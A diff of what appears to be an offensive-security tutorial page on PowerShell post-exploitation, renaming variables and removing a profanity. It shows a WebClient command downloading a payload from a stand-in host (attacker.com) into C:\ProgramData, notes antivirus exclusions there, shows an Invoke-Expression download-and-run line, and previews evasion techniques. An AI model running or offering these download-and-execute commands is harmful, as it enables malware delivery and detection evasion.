@@ -333,14 +333,14 @@ Get-Module -ListAvailable</code></pre>
 
         <p>Consider <code>System.Net.WebClient</code>:</p>
 
-        <pre><code>$clienteweb = New-Object System.Net.WebClient
+        <pre><code>$webclient = New-Object System.Net.WebClient
 $payload    = "https://attacker.com/payload.exe"
-$caminho    = "C:\ProgramData\wmlc.exe"
-$clienteweb.DownloadFile($payload, $caminho)</code></pre>
+$path    = "C:\ProgramData\wmlc.exe"
+$webclient.DownloadFile($payload, $path)</code></pre>
 
         <p>Breaking this down:</p>
 
-        <pre><code>$clienteweb = New-Object System.Net.WebClient</code></pre>
+        <pre><code>$webclient = New-Object System.Net.WebClient</code></pre>
 
         <p>Instantiates a WebClient object into a variable.</p>
 
@@ -348,11 +348,11 @@ $clienteweb.DownloadFile($payload, $caminho)</code></pre>
 
         <p>Stores the URL of the file to download.</p>
 
-        <pre><code>$caminho = "C:\ProgramData\wmlc.exe"</code></pre>
+        <pre><code>$path = "C:\ProgramData\wmlc.exe"</code></pre>
 
         <p>Stores the destination path. <code>C:\ProgramData</code> is often writable by standard users and is frequently excluded from antivirus real-time scanning—a detail worth remembering.</p>
 
-        <pre><code>$clienteweb.DownloadFile($payload, $caminho)</code></pre>
+        <pre><code>$webclient.DownloadFile($payload, $path)</code></pre>
 
         <p>Executes the download.</p>
 
@@ -588,7 +588,7 @@ Invoke-Expression $wc.DownloadString($url)</code></pre>
 
         <p>PowerShell is a formidable offensive tool. Its native presence, deep integration with .NET, COM, and WMI, and its ability to execute entirely in memory make it indispensable for post-exploitation. The techniques covered here, like pipeline manipulation, module importation, object instantiation, fileless download and execution, XML-based payload delivery, and execution policy bypass form the foundation of PowerShell tradecraft.</p>
 
-        <p>If someone ever tells you PowerShell is "just a command prompt," you now have fucking 252 reasons to disagree.</p>
+        <p>If someone ever tells you PowerShell is "just a command prompt," you now have 252 reasons to disagree.</p>
 
         <p>In the next article, we will dive into <strong>evasion techniques using PowerShell</strong>,covering user-agent spoofing to blend with legitimate browser traffic, proxy-aware downloads that traverse corporate infrastructure without raising alarms, obfuscation with tools like Invoke-Obfuscation, and more. Stay tuned.</p>
 
